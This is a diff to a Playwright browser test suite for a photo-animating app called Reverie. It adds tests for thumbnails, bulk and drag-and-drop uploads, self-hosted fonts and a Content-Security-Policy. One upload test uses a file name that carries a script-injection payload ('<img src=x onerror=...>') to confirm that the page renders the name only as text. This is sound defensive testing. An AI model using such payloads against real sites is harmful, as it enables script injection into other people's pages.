@@ -2,8 +2,9 @@
 
 Each test gets its own server (tests/browser_server.py, a subprocess on a free port with
 a throwaway MEMORIA_DATA) and its own browser context in headless Google Chrome. Nothing
-touches the real data folder, a GPU, or the network: requests to anything but the local
-server are answered empty, and must be for Google Fonts.
+touches the real data folder, a GPU, or the network: the page has no reason to ask for
+anything but the local server (its fonts are served from there too), and a request to
+anywhere else is answered empty and fails the test.
 
 The module skips when Playwright, Chrome or an ffmpeg binary is missing.
 
@@ -14,8 +15,9 @@ A take whose prompt contains "holdtake" waits at "generating 50%" until the test
 server.release(), which is how the developing state is observed without sleeping. The
 other marker words are listed in tests/browser_server.py.
 
-Every test fails on an unexpected console error, uncaught page error, request to an
-unexpected host, or traceback in the server log (see the `launch` fixture).
+Every test fails on an unexpected console error, uncaught page error, request to another
+host, Content-Security-Policy violation, or traceback in the server log (see the `launch`
+fixture).
 
 """
 import io
@@ -45,7 +47,11 @@ HERE = Path(__file__).resolve().parent
 ROOT = HERE.parent
 TIMEOUT_MS = 6000
 QUICK_MS = 800  # for an expectation a known bug keeps from ever coming true
-FONT_HOSTS = ("https://fonts.googleapis.com/", "https://fonts.gstatic.com/")
+FONT_FAMILIES = ("Young Serif", "Instrument Sans", "Space Mono", "Caveat")
+
+# Tell the test about anything the page's Content-Security-Policy refuses, as it happens.
+REPORT_CSP = """document.addEventListener("securitypolicyviolation", e => window.__reportCsp(
+  JSON.stringify({directive: e.effectiveDirective, blocked: e.blockedURI, sample: e.sample, line: e.lineNumber})));"""
 
 # Run the page's short polling intervals 20x faster. The 15 s album refresh is left alone.
 FAST_POLLING = """(() => {
@@ -53,8 +59,8 @@ FAST_POLLING = """(() => {
   window.setInterval = (fn, ms, ...rest) => real(fn, ms && ms <= 5000 ? Math.max(50, ms / 20) : ms, ...rest);
 })();"""
 
-MOTION_SUFFIX = "Photorealistic, home-video feel."
-NEGATIVE = "worst quality, distorted faces, extra limbs, warping, jump cuts, text, watermark"
+MOTION_SUFFIX = "Home movie footage."
+NEGATIVE = "worst quality, inconsistent motion, blurry, jittery, distorted"
 GENERIC_SENTENCE = ("Something went wrong making this take. Try Imagine again; if it keeps "
                     "failing, restart Reverie.")
 NO_KEY_SENTENCE = ("Restore needs a fal.ai account key and none is set up. "
@@ -74,6 +80,13 @@ def jpeg(color=(180, 120, 90), size=(64, 48)) -> bytes:
     buf = io.BytesIO()
     Image.new("RGB", size, color).save(buf, format="JPEG")
     return buf.getvalue()
+
+
+def file_payload(name: str, data: bytes, mime: str | None = None) -> dict:
+    """A file as Playwright's set_input_files takes it."""
+    guess = {"jpg": "image/jpeg", "jpeg": "image/jpeg", "png": "image/png", "webp": "image/webp"}
+    return {"name": name, "mimeType": mime or guess.get(name.rsplit(".", 1)[-1].lower(), "application/octet-stream"),
+            "buffer": data}
 
 
 # ------------------------------------------------------------------ server
@@ -213,6 +226,10 @@ class Reverie:
         self.console_errors: list[str] = []
         self.page_errors: list[str] = []
         self.blocked: list[str] = []
+        self.request_urls: list[str] = []       # every request the page made, in order
+        self.request_failures: list[tuple[str, str]] = []
+        self.csp_violations: list[dict] = []
+        self.expected_csp: list[str] = []       # directives a test breaks on purpose
         self.allowed_console: list[re.Pattern] = []
         self.batch_urls: list[str] = []
         page.on("console", self._on_console)
@@ -228,6 +245,14 @@ class Reverie:
 
     def unexpected_console_errors(self) -> list[str]:
         return [e for e in self.console_errors if not any(p.search(e) for p in self.allowed_console)]
+
+    def unexpected_csp_violations(self) -> list[dict]:
+        return [v for v in self.csp_violations if v["directive"] not in self.expected_csp]
+
+    def requests_elsewhere(self) -> list[str]:
+        """Requests that were not for this server or for data the page already held."""
+        return [u for u in self.request_urls
+                if not u.startswith((self.server.url + "/", "data:", "blob:"))]
 
     # --- locators
     @property
@@ -271,6 +296,20 @@ class Reverie:
 
     def choose_file(self, name="photo.jpg", data: bytes | None = None, mime="image/jpeg"):
         self.page.set_input_files("#file-input", {"name": name, "mimeType": mime, "buffer": data or jpeg()})
+
+    def choose_files(self, files: list[tuple]):
+        """Several at once: (name, bytes) or (name, bytes, mime) each."""
+        self.page.set_input_files("#file-input", [file_payload(*f) for f in files])
+
+    def watch_toasts(self):
+        """Record every toast from now on (toast_texts), so passing ones can be checked."""
+        self.page.evaluate("""() => { window.__toasts = [];
+          new MutationObserver(() => { const t = document.querySelector('#toast')?.textContent;
+            if (t && window.__toasts.at(-1) !== t) window.__toasts.push(t); })
+            .observe(document.querySelector('#toasts'), {childList: true, subtree: true, characterData: true}); }""")
+
+    def toast_texts(self) -> list[str]:
+        return self.page.evaluate("window.__toasts")
 
     def upload(self, caption: str, color=(180, 120, 90), size=(64, 48)) -> str:
         with self.page.expect_response(
@@ -429,6 +468,8 @@ def launch(chrome, servers):
         started.append((rv, context))
         context.set_default_timeout(TIMEOUT_MS)
         context.add_init_script(FAST_POLLING)
+        context.expose_binding("__reportCsp", lambda source, v: rv.csp_violations.append(json.loads(v)))
+        context.add_init_script(REPORT_CSP)
 
         def block(r):  # no network: anything not for the local server is answered empty
             rv.blocked.append(r.request.url)
@@ -436,6 +477,12 @@ def launch(chrome, servers):
 
         context.route(re.compile(rf"^(?!{re.escape(server.url)}/)"), block)
         rv.page.on("request", lambda r: rv.batch_urls.append(r.url) if "/api/batches/" in r.url else None)
+        rv.page.on("request", lambda r: rv.request_urls.append(r.url))
+        # Playwright only starts catching file choosers once something listens for them, and
+        # switching that on takes a moment: listen from the start, so a chooser opened by a
+        # key press right after expect_file_chooser() is never missed.
+        rv.page.on("filechooser", lambda _chooser: None)
+        rv.page.on("requestfailed", lambda r: rv.request_failures.append((r.url, r.failure or "")))
         rv.goto()
         return rv
 
@@ -454,9 +501,11 @@ def launch(chrome, servers):
                 problems.append(f"console errors: {rv.unexpected_console_errors()}")
             if rv.page_errors:
                 problems.append(f"uncaught page errors: {rv.page_errors}")
-            strays = [u for u in rv.blocked if not u.startswith(FONT_HOSTS)]
+            strays = sorted(set(rv.blocked) | set(rv.requests_elsewhere()))
             if strays:
-                problems.append(f"requests to unexpected hosts: {strays}")
+                problems.append(f"requests to other hosts: {strays}")
+            if rv.unexpected_csp_violations():
+                problems.append(f"Content-Security-Policy violations: {rv.unexpected_csp_violations()}")
             if "Traceback" in log:
                 problems.append(f"server traceback:\n{log}")
     assert not problems, "\n".join(problems)
@@ -476,8 +525,9 @@ def test_empty_album_then_upload_adds_a_print(rv):
     expect(page.locator(".empty")).to_have_text("The tray is empty. Add a photo and watch the memory develop.")
     expect(page.locator(".tab")).to_have_text(["EVERYTHING", "+ ADD A PHOTO"])
     expect(rv.prints).to_have_count(0)
-    # the page asked for its fonts and nothing else outside the server; none of it left the machine
-    assert rv.blocked and all(u.startswith(FONT_HOSTS) for u in rv.blocked)
+    # the page asked this server for everything, its fonts included, and no one else for anything
+    assert not rv.blocked and not rv.requests_elsewhere()
+    assert server.url + "/fonts.css" in rv.request_urls
 
     data = jpeg((40, 90, 160))
     with page.expect_response(lambda r: r.request.method == "POST" and "/api/photos?" in r.url) as info:
@@ -566,7 +616,8 @@ def test_direct_a_memory_from_scene_to_takes_drawer(rv):
     expect(page.locator(".chip.on")).to_have_text(["1 take", "5 seconds", "Standard size"])
     expect(rv.preflight).to_have_text(
         "1 take at these settings needs about 6.6 GB of graphics memory; "
-        "you have 7.5 GB free of 8.0 GB. Expect about 4 minutes in all.")
+        "you have 7.5 GB free of 8.0 GB. Expect about 5 minutes in all, including loading the "
+        "model, which happens only once. That is a guess until the first take is done.")
     expect(rv.preflight).not_to_have_class(re.compile("warn"))
 
     # scene, then era and occasion pack; the scene survives the re-renders
@@ -587,7 +638,8 @@ def test_direct_a_memory_from_scene_to_takes_drawer(rv):
     expect(page.locator(".chip.on[data-takes]")).to_have_text(["2 takes"])
     expect(rv.preflight).to_have_text(
         "2 takes at these settings need about 6.6 GB of graphics memory each (they're made one "
-        "at a time); you have 7.5 GB free of 8.0 GB. Expect about 8 minutes in all.")
+        "at a time); you have 7.5 GB free of 8.0 GB. Expect about 9 minutes in all, including "
+        "loading the model, which happens only once. That is a guess until the first take is done.")
 
     batch = rv.imagine()
     assert len(batch["clip_ids"]) == 2
@@ -600,7 +652,7 @@ def test_direct_a_memory_from_scene_to_takes_drawer(rv):
     rv.dev.wait_for()
     expect(rv.dev).to_be_visible()
     rv.wait_developing()
-    expect(rv.dev.locator(".dev-detail")).to_contain_text(re.compile(r"TAKE 1 OF 2 · GENERATING 50% · ABOUT \d+ MIN LEFT"))
+    expect(rv.dev.locator(".dev-detail")).to_contain_text(re.compile(r"TAKE 1 OF 2 · GENERATING 50% · ABOUT \d+ MINUTES — A GUESS UNTIL THE FIRST ONE IS DONE"))
     expect(rv.dev.locator(".dev-stage")).to_contain_text("Imagining motion…")
     expect(rv.dev.locator("#dev-close")).to_have_text("CLOSE — IT KEEPS DEVELOPING")
     expect(rv.dev.locator(".dev-photo img")).to_have_attribute("src", re.compile(r"^/media/originals/"))
@@ -629,8 +681,9 @@ def test_direct_a_memory_from_scene_to_takes_drawer(rv):
     assert len(calls) == 2
     for call in calls:
         assert call["prompt"].startswith(
-            "Snow starts falling outside the window, holdtake. gentle unwrapping motion, twinkling "
-            "tree lights. warm Kodachrome slide film look, deep grain. The scene continues naturally")
+            "Snow starts falling outside the window, holdtake. Gentle unwrapping motion, twinkling "
+            "tree lights. Everything else in the photograph stays as it is. Small, natural movements. The camera is fixed on a tripod. "
+            "Warm Kodachrome slide film look, deep grain. ")
         assert call["prompt"].endswith(MOTION_SUFFIX)
         assert call["exact"] is True and call["backend"] == "local"
         assert call["negative_prompt"] == NEGATIVE
@@ -800,7 +853,8 @@ def test_scene_suggestion_fills_the_scene_box(rv):
     # the suggestion is what gets sent when the button is pressed
     rv.imagine()
     rv.wait_takes(1)
-    assert server.calls()[0]["prompt"].startswith(browser_server.SUGGESTION.rstrip(".") + ". faded 1980s print")
+    assert server.calls()[0]["prompt"].startswith(browser_server.SUGGESTION.rstrip(".") + ". Everything else in the photograph stays as it is. Small, natural movements. The camera is fixed on a tripod. "
+                                                + "Faded 1980s print")
     page.locator("#close-drawer").click()
 
     # helper unreachable (the fake refuses for the Ballgame pack): a sentence, and the scene is kept
@@ -865,7 +919,7 @@ def test_tapping_faces_directs_people(rv):
         {"name": "Person 1", "action": "looks up and waves", "line": "Merry Christmas"}]
     rv.wait_takes(1)
     assert server.calls()[0]["prompt"].startswith(
-        'Person 1 looks up and waves. Person 1 says "Merry Christmas". the tree lights blink. ')
+        'Person 1 looks up and waves. Person 1 says "Merry Christmas". The tree lights blink. ')
 
 
 # ------------------------------------------------------------------ pre-flight
@@ -882,7 +936,7 @@ def test_preflight_line_follows_the_settings_on_a_tight_gpu(launch):
         "3-second clip or the small size.")
     page.locator('[data-seconds="3"]').click()
     expect(rv.preflight).to_contain_text("needs about 5.8 GB")
-    expect(rv.preflight).to_contain_text("Expect about 4 minutes in all.")
+    expect(rv.preflight).to_contain_text("Expect about 5 minutes in all, including loading the model")
     expect(rv.preflight).not_to_have_class(re.compile(r"\bwarn\b"))
     page.locator('[data-seconds="5"]').click()
     page.locator('[data-size="small"]').click()
@@ -890,7 +944,8 @@ def test_preflight_line_follows_the_settings_on_a_tight_gpu(launch):
     expect(rv.preflight).not_to_have_class(re.compile(r"\bwarn\b"))
     page.locator('[data-takes="3"]').click()
     expect(rv.preflight).to_contain_text("3 takes at these settings need about 5.6 GB of graphics memory each")
-    expect(rv.preflight).to_contain_text("Expect about 12 minutes in all.")
+    expect(rv.preflight).to_contain_text("Expect about 13 minutes in all, including loading the model, "
+                                         "which happens only once. That is a guess until the first take is done.")
 
 
 def test_preflight_line_without_a_gpu_and_for_restore_without_a_key(launch):
@@ -1136,7 +1191,8 @@ def test_details_show_the_recipe_of_a_take(rv):
         # exactly what the model received, not a paraphrase
         assert recipe["PROMPT"] == calls[i]["prompt"]
         assert recipe["PROMPT"].startswith(
-            "she smooths her apron. steam rises off dishes, plates are passed. "
+            "She smooths her apron. Steam rises off dishes, plates are passed. "
+            "Everything else in the photograph stays as it is. Small, natural movements. The camera is fixed on a tripod. "
             "2000s disposable camera, hard flash, cool cast. ")
         assert recipe["NEGATIVE"] == calls[i]["negative_prompt"] == NEGATIVE
         assert recipe["SEED"] == str(calls[i]["seed"])
@@ -1597,3 +1653,620 @@ def test_purging_originals_names_the_count_and_needs_it_confirmed(rv):
     expect(rv.print_(keeper)).to_be_visible()
     page.reload()
     expect(rv.prints).to_have_count(1)
+
+
+# ------------------------------------------------------------------ 7. thumbnails in the album
+
+
+def png(color=(90, 120, 180), size=(64, 48)) -> bytes:
+    from PIL import Image
+    buf = io.BytesIO()
+    Image.new("RGB", size, color).save(buf, format="PNG")
+    return buf.getvalue()
+
+
+def test_album_shows_thumbnails_and_every_other_screen_the_original(rv):
+    page, server = rv.page, rv.server
+    pid = rv.upload("lake week", size=(1600, 1200))
+    photo = rv.api("/api/photos")[0]
+    assert photo["thumb"].startswith("/media/thumbs/") and photo["url"].startswith("/media/originals/")
+    assert (photo["width"], photo["height"]) == (1600, 1200)
+
+    # the print loads the small copy, lazily, with the photo's own size to hold the layout
+    img = rv.print_(pid).locator(".frame img")
+    expect(img).to_have_attribute("src", photo["thumb"])
+    expect(img).to_have_attribute("loading", "lazy")
+    expect(img).to_have_attribute("decoding", "async")
+    expect(img).to_have_attribute("width", "1600")
+    expect(img).to_have_attribute("height", "1200")
+    page.wait_for_function("i => i.complete && i.naturalWidth === 640 && i.naturalHeight === 480", arg=img.element_handle())
+    assert server.url + photo["url"] not in rv.request_urls, "the album fetched the full original"
+    # the size attributes change nothing on screen: the picture still fills its frame exactly
+    assert page.evaluate("""id => { const f = document.querySelector(`[data-print="${id}"] .frame`);
+        const a = f.getBoundingClientRect(), b = f.querySelector('img').getBoundingClientRect();
+        return [a.x, a.y, a.width, a.height].every((v, i) => Math.abs(v - [b.x, b.y, b.width, b.height][i]) < 0.01)
+          && getComputedStyle(f.querySelector('img')).objectFit === 'cover'; }""", pid)
+
+    # Direct, the developing print and the picture under each take are the original
+    rv.open(pid)
+    direct = page.locator(".direct-photo img")
+    expect(direct).to_have_attribute("src", photo["url"])
+    page.wait_for_function("i => i.complete && i.naturalWidth === 1600", arg=direct.element_handle())
+    page.locator("#scene").fill("the water glitters holdtake")
+    rv.imagine()
+    rv.wait_developing()
+    expect(page.locator("#dev .dev-photo img")).to_have_attribute("src", photo["url"])
+    server.release()
+    rv.wait_takes(1)
+    expect(rv.takes.locator(".take-frame img")).to_have_attribute("src", photo["url"])
+
+
+def test_a_missing_thumbnail_falls_back_to_the_photo_itself(rv):
+    page = rv.page
+    pid = rv.upload("lake week", size=(800, 600))
+    photo = rv.api("/api/photos")[0]
+    rv.allow_console(r"status of 404 .*/media/thumbs/")
+    page.route("**/media/thumbs/**", lambda r: r.fulfill(status=404, body=""))
+    page.reload()
+    img = rv.print_(pid).locator(".frame img")
+    expect(img).to_have_attribute("src", photo["url"])
+    page.wait_for_function("i => i.complete && i.naturalWidth === 800", arg=img.element_handle())
+
+
+def test_a_photo_list_without_thumbnails_still_shows_the_album(rv):
+    """An older server answer (no thumb, no size) must not break the print."""
+    page = rv.page
+    pid = rv.upload("lake week")
+    old = [{k: v for k, v in p.items() if k not in ("thumb", "width", "height")} for p in rv.api("/api/photos")]
+    page.route(re.compile(r"/api/photos$"), lambda r: r.fulfill(json=old))
+    page.reload()
+    img = rv.print_(pid).locator(".frame img")
+    expect(img).to_have_attribute("src", old[0]["url"])
+    assert img.get_attribute("width") is None and img.get_attribute("height") is None
+
+
+# ------------------------------------------------------------------ 8. adding several photos
+
+
+NOT_A_PHOTO = "That file isn't a photo Reverie can use. Choose a JPG, PNG or WebP."
+
+
+def bulk_requests(rv: Reverie) -> list[int]:
+    """How many files each request to the bulk route has carried so far."""
+    return rv.bulk_counts
+
+
+@pytest.fixture()
+def rvb(rv) -> Reverie:
+    """rv, counting the files in every bulk request and recording every toast."""
+    rv.bulk_counts = []
+    rv.page.on("request", lambda r: rv.bulk_counts.append((r.post_data_buffer or b"").count(b'name="files"'))
+               if r.url.endswith("/api/photos/bulk") else None)
+    rv.watch_toasts()
+    return rv
+
+
+def test_adding_several_photos_at_once_with_a_duplicate_and_a_non_photo(rvb):
+    rv, page, server = rvb, rvb.page, rvb.server
+    known = jpeg((1, 2, 3))
+    with page.expect_response(lambda r: "/api/photos?" in r.url):
+        rv.choose_file(name="known.jpg", data=known)
+        rv.modal_button("Skip").click()
+    expect(rv.prints).to_have_count(1)
+    assert page.locator("#file-input").evaluate("i => i.multiple")
+    sneaky = "<img src=x onerror=window.__xss=1>.jpg"
+
+    # "Not now" and Escape add nothing
+    rv.choose_files([("a.jpg", jpeg((9, 9, 9))), ("b.jpg", jpeg((8, 8, 8)))])
+    expect(rv.modal.locator(".modal-title")).to_have_text("Add 2 photos to the shoebox?")
+    rv.modal_button("Not now").click()
+    expect(rv.modal).to_have_count(0)
+    rv.choose_files([("a.jpg", jpeg((9, 9, 9))), ("b.jpg", jpeg((8, 8, 8)))])
+    rv.modal.wait_for()
+    page.keyboard.press("Escape")
+    expect(rv.modal).to_have_count(0)
+    assert bulk_requests(rv) == [] and len(rv.api("/api/photos")) == 1
+
+    rv.choose_files([
+        ("lake-1.jpg", jpeg((10, 20, 30))), ("lake-2.png", png()), ("again.jpg", known),
+        ("notes.txt", b"not a photo", "text/plain"), (sneaky, b"GIF89a not really a jpeg", "image/jpeg"),
+    ])
+    rv.modal.wait_for()
+    expect(rv.modal).to_have_attribute("role", "dialog")
+    expect(rv.modal.locator(".modal-title")).to_have_text("Add 5 photos to the shoebox?")
+    expect(rv.modal).to_contain_text("A caption is optional. It goes on every one of them.")
+    field = rv.modal.locator("#modal-input")
+    expect(field).to_be_focused()
+    expect(field).to_have_attribute("placeholder", "e.g. the summer at the lake")
+    expect(rv.modal.get_by_role("button")).to_have_text(["Add to the shoebox", "Not now"])
+    field.fill("the summer at the lake")
+    with page.expect_response(lambda r: r.url.endswith("/api/photos/bulk")) as info:
+        rv.modal_button("Add to the shoebox").click()
+    body = info.value.json()
+    assert [len(body[k]) for k in ("added", "duplicates", "skipped")] == [2, 1, 2]
+
+    # one plain summary, and a quiet card naming what couldn't be used and why
+    summary = "Added 2 photos. 1 was already in the shoebox. 2 couldn't be used."
+    expect(rv.toast).to_have_text(summary)
+    assert rv.toast_texts() == ["Adding 5 photos… 0 so far", summary]
+    assert page.locator("#toasts").get_attribute("role") == "status"
+    rv.modal.wait_for()
+    expect(rv.modal.locator(".modal-title")).to_have_text("2 couldn't be used")
+    expect(rv.modal).to_contain_text(summary)
+    rows = rv.modal.locator(".unused li")
+    expect(rows).to_have_count(2)
+    expect(rows.nth(0).locator("div")).to_have_text(["notes.txt", NOT_A_PHOTO])
+    expect(rows.nth(1).locator("div")).to_have_text([sneaky, NOT_A_PHOTO])
+    # the file name is shown as text: it made no element and ran nothing
+    expect(rv.modal.locator("img")).to_have_count(0)
+    assert page.evaluate("window.__xss") is None
+    expect(rv.modal_button("Close")).to_be_focused()
+    rv.modal_button("Close").click()
+    expect(rv.modal).to_have_count(0)
+    expect(page.locator("#add-photo")).to_be_focused()
+
+    # the album has the two new prints, captioned alike; the known photo was not added twice
+    expect(rv.prints).to_have_count(3)
+    expect(rv.prints.locator(".caption")).to_have_text(["the summer at the lake", "the summer at the lake", ""],
+                                                       use_inner_text=True)
+    assert bulk_requests(rv) == [5]
+    assert server.rows("SELECT COUNT(*) AS n FROM photos")[0]["n"] == 3
+    assert not page.locator(".spinner, [class*=spin], progress").count()
+
+
+def test_many_photos_go_in_batches_and_a_dropped_connection_keeps_what_was_added(rvb):
+    rv, page = rvb, rvb.page
+    files = [(f"roll-{i:02}.jpg", jpeg((i * 11 % 256, i * 7 % 256, 40 + i))) for i in range(22)]
+    # the page splits by count and by size, never one huge request
+    assert page.evaluate("chunkPhotos(Array.from({length: 45}, () => ({size: 1000}))).map(c => c.length)") == [20, 20, 5]
+    assert page.evaluate("chunkPhotos([50, 40, 30, 60, 90, 1].map(mb => ({size: mb * 2 ** 20}))).map(c => c.length)") \
+        == [1, 2, 1, 1, 1]
+
+    seen = []
+
+    def drop_the_second(route):
+        seen.append(1)
+        route.abort("connectionreset") if len(seen) == 2 else route.continue_()
+
+    rv.allow_console(r"ERR_CONNECTION_RESET")
+    page.route(re.compile(r"/api/photos/bulk$"), drop_the_second)
+    rv.choose_files(files)
+    expect(rv.modal.locator(".modal-title")).to_have_text("Add 22 photos to the shoebox?")
+    rv.modal_button("Add to the shoebox").click()
+    summary = ("Added 20 photos. 2 were not sent. Reverie stopped answering. "
+               "Check that Reverie is still running, then try again.")
+    expect(rv.toast).to_have_text(summary)
+    assert rv.toast_texts() == ["Adding 22 photos… 0 so far", "Adding 22 photos… 20 so far", summary]
+    expect(rv.modal).to_have_count(0)            # nothing was unusable, so no second card
+    expect(rv.prints).to_have_count(20)
+    assert bulk_requests(rv) == [20, 2]
+    assert len(rv.api("/api/photos")) == 20
+
+    # choosing the same photos again is safe: only the two that never arrived are added
+    page.unroute(re.compile(r"/api/photos/bulk$"))
+    rv.choose_files(files)
+    rv.modal_button("Add to the shoebox").click()
+    expect(rv.toast).to_have_text("Added 2 photos. 20 were already in the shoebox.")
+    expect(rv.prints).to_have_count(22)
+    expect(rv.prints.locator(".caption")).to_have_text([""] * 22, use_inner_text=True)
+    assert bulk_requests(rv) == [20, 2, 20, 2]
+    assert not page.evaluate("state.adding")
+
+
+def test_a_refused_batch_says_why_and_adds_nothing(rvb):
+    rv, page = rvb, rvb.page
+    rv.allow_console(r"status of 400 .*/api/photos/bulk")
+    sentence = "That's more photos than Reverie can take in one go. Add up to 200 at a time."
+    page.route(re.compile(r"/api/photos/bulk$"), lambda r: r.fulfill(status=400, json={"detail": sentence}))
+    rv.choose_files([("a.jpg", jpeg((9, 9, 9))), ("b.jpg", jpeg((8, 8, 8)))])
+    rv.modal_button("Add to the shoebox").click()
+    expect(rv.toast).to_have_text(f"No photos were added. 2 were not sent. {sentence}")
+    expect(rv.prints).to_have_count(0)
+
+
+DROP = """([type, files, selector, text]) => {
+  const dt = new DataTransfer();
+  for (const f of files) dt.items.add(new File([new Uint8Array(f.bytes)], f.name, {type: f.type}));
+  if (text) dt.setData("text/plain", text);
+  const ev = new DragEvent(type, {dataTransfer: dt, bubbles: true, cancelable: true});
+  document.querySelector(selector).dispatchEvent(ev);
+  return ev.defaultPrevented;
+}"""
+
+
+def drag(page, kind: str, files=(), selector=".grid", text=None) -> bool:
+    """Dispatch a drag event carrying real File objects; returns whether the page took it."""
+    payload = [{"name": n, "bytes": list(b), "type": "image/jpeg" if n.endswith(".jpg") else "text/plain"}
+               for n, b in files]
+    return page.evaluate(DROP, [kind, payload, selector, text])
+
+
+def test_photos_dropped_onto_the_album_are_added_the_same_way(rvb):
+    rv, page = rvb, rvb.page
+    tab = page.locator("#add-photo")
+    two = [("porch.jpg", jpeg((70, 80, 90))), ("yard.jpg", jpeg((90, 80, 70)))]
+    colours = "() => { const s = getComputedStyle(document.querySelector('#add-photo')); return [s.borderTopColor, s.color]; }"
+    token = """n => { const d = document.createElement('i'); d.style.color = `var(${n})`; document.body.append(d);
+               const c = getComputedStyle(d).color; d.remove(); return c; }"""
+    resting = page.evaluate(colours)
+    chrome_before = page.locator("body *").count()
+
+    # holding files over the page only changes the add-photo tab, using existing colours
+    assert drag(page, "dragover", two) is True
+    expect(tab).to_have_class(re.compile(r"\bdrop\b"))
+    assert page.evaluate(colours) == [page.evaluate(token, "--safelight"), page.evaluate(token, "--text")]
+    assert page.locator("body *").count() == chrome_before
+    page.evaluate("document.dispatchEvent(new DragEvent('dragleave', {bubbles: true}))")   # left the window
+    expect(tab).not_to_have_class(re.compile(r"\bdrop\b"))
+    assert page.evaluate(colours) == resting
+    # dragged text is not photos: nothing reacts
+    assert drag(page, "dragover", text="hello") is False
+    expect(tab).not_to_have_class(re.compile(r"\bdrop\b"))
+
+    # dropping several asks once, then adds them through the bulk route
+    drag(page, "dragover", two)
+    assert drag(page, "drop", two) is True
+    expect(tab).not_to_have_class(re.compile(r"\bdrop\b"))
+    expect(rv.modal.locator(".modal-title")).to_have_text("Add 2 photos to the shoebox?")
+    with page.expect_response(lambda r: r.url.endswith("/api/photos/bulk")):
+        rv.modal_button("Add to the shoebox").click()
+    expect(rv.toast).to_have_text("Added 2 photos.")
+    expect(rv.prints).to_have_count(2)
+    expect(tab).to_be_focused()
+
+    # dropping one is the same as choosing one: the caption card and the single-photo route
+    assert drag(page, "drop", [("gran.jpg", jpeg((5, 50, 150)))], selector=".print") is True
+    expect(rv.modal.locator(".modal-title")).to_have_text("A caption for this one?")
+    rv.modal.locator("#modal-input").fill("mom's mother, 1967")
+    with page.expect_response(lambda r: r.request.method == "POST" and "/api/photos?" in r.url):
+        rv.modal_button("Add to the shoebox").click()
+    expect(rv.prints).to_have_count(3)
+    expect(rv.prints.first.locator(".caption")).to_have_text("mom's mother, 1967")
+
+    # a non-photo in the drop is explained like any other
+    drag(page, "drop", [("deck.jpg", jpeg((150, 50, 5))), ("list.txt", b"milk, eggs")])
+    rv.modal_button("Add to the shoebox").click()
+    expect(rv.modal.locator(".modal-title")).to_have_text("One couldn't be used")
+    expect(rv.modal.locator(".unused li div")).to_have_text(["list.txt", NOT_A_PHOTO])
+    rv.modal_button("Close").click()
+    expect(rv.prints).to_have_count(4)
+
+    # while a card is open, and on the Direct screen, a drop is swallowed and adds nothing
+    rv.choose_file(data=jpeg((1, 1, 1)))
+    rv.modal.wait_for()
+    assert drag(page, "dragover", two, selector=".modal") is True
+    expect(tab).not_to_have_class(re.compile(r"\bdrop\b"))
+    assert drag(page, "drop", two, selector=".modal") is True
+    expect(rv.modal.locator(".modal-title")).to_have_text("A caption for this one?")
+    page.keyboard.press("Escape")
+    rv.open(rv.api("/api/photos")[0]["id"])
+    assert drag(page, "drop", two, selector=".direct-grid") is True
+    expect(rv.modal).to_have_count(0)
+    assert len(rv.api("/api/photos")) == 4
+    assert bulk_requests(rv) == [2, 2]
+
+
+# ------------------------------------------------------------------ 9. nothing leaves; the policy holds
+
+
+def test_the_four_typefaces_come_from_this_server_and_are_applied(rv):
+    page, server = rv.page, rv.server
+    pid = rv.upload("the year of the train set")
+    rv.open(pid)            # between them the album and Direct use all four families
+    rv.back_to_album()
+    page.wait_for_function("""want => { const got = new Set([...document.fonts]
+        .filter(f => f.status === 'loaded').map(f => f.family.replace(/["']/g, '')));
+        return want.every(f => got.has(f)); }""", arg=list(FONT_FAMILIES))
+    page.evaluate("document.fonts.ready.then(() => true)")
+    assert page.evaluate("[...document.fonts].filter(f => f.status === 'error').length") == 0
+    # The faces the screens have used so far are in. (check() also says yes for a family
+    # that does not exist, so the loaded faces above and the widths below carry the proof.)
+    for spec in ('16px "Young Serif"', '16px "Instrument Sans"', '16px "Space Mono"', '700 16px "Space Mono"', '16px "Caveat"'):
+        assert page.evaluate("f => document.fonts.check(f)", spec), spec
+    for family, weights in (("Young Serif", [400]), ("Instrument Sans", [400, 500, 600]),
+                            ("Space Mono", [400, 700]), ("Caveat", [500, 600])):
+        for w in weights:   # every weight the stylesheet declares can be loaded, used yet or not
+            spec = f'{w} 16px "{family}"'
+            assert page.evaluate("f => document.fonts.load(f).then(faces => faces.length)", spec) >= 1, spec
+            assert page.evaluate("f => document.fonts.check(f)", spec), spec
+        # and it really draws differently from the fallback it would otherwise get
+        fallback = "serif" if family == "Space Mono" else "monospace"
+        widths = page.evaluate("""([fam, fb]) => { const c = document.createElement('canvas').getContext('2d');
+            const w = f => { c.font = f; return c.measureText('Reverie, the shoebox from the attic 1967').width; };
+            return [w(`40px "${fam}", ${fb}`), w(`40px ${fb}`)]; }""", [family, fallback])
+        assert abs(widths[0] - widths[1]) > 1, (family, widths)
+    # what the page itself asks for, on real elements
+    used = page.evaluate("""() => Object.fromEntries(['.wordmark', '.tagline', '.tab', 'body'].map(
+        s => [s, getComputedStyle(document.querySelector(s)).fontFamily.split(',')[0].replace(/["']/g, '')]))""")
+    assert used == {".wordmark": "Young Serif", ".tagline": "Caveat", ".tab": "Space Mono", "body": "Instrument Sans"}
+    # every font file the page asked for came from this server, as a font, cacheable for a year
+    asked = sorted({u for u in rv.request_urls if "/fonts/" in u})
+    assert {u.rsplit("/", 1)[1].split("-")[0] for u in asked} == {"youngserif", "instrumentsans", "spacemono", "caveat"}
+    for url in asked:
+        assert url.startswith(server.url + "/fonts/")
+        r = page.request.get(url)
+        assert r.status == 200 and r.headers["content-type"] == "font/woff2", url
+        assert r.headers["cache-control"] == "public, max-age=31536000, immutable"
+        assert r.body()[:4] == b"wOF2"
+    assert not page.locator('link[href*="//"], script[src]').count()
+
+
+def test_a_whole_session_asks_only_this_server_and_never_breaks_the_policy(rv):
+    """Every screen and card, start to finish: each request is recorded, and so is anything
+    the Content-Security-Policy refuses. The `launch` fixture checks the same two things
+    after every other test too; this one walks the whole app in one go and says so."""
+    page, server = rv.page, rv.server
+    doc = page.request.get(server.url + "/")
+    policy = doc.headers["content-security-policy"]
+    import base64
+    import hashlib
+    [script] = re.findall(r"<script>(.*?)</script>", doc.text(), re.S)
+    assert f"script-src 'sha256-{base64.b64encode(hashlib.sha256(script.encode()).digest()).decode()}';" in policy
+    assert policy.startswith("default-src 'none'; ")
+
+    # album: one photo, then several at once with one that can't be used
+    pid = rv.upload("the year of the train set", size=(800, 600))
+    rv.choose_files([("a.jpg", jpeg((9, 9, 9))), ("b.png", png()), ("notes.txt", b"no", "text/plain")])
+    rv.modal_button("Add to the shoebox").click()
+    expect(rv.modal.locator(".modal-title")).to_have_text("One couldn't be used")
+    rv.modal_button("Close").click()
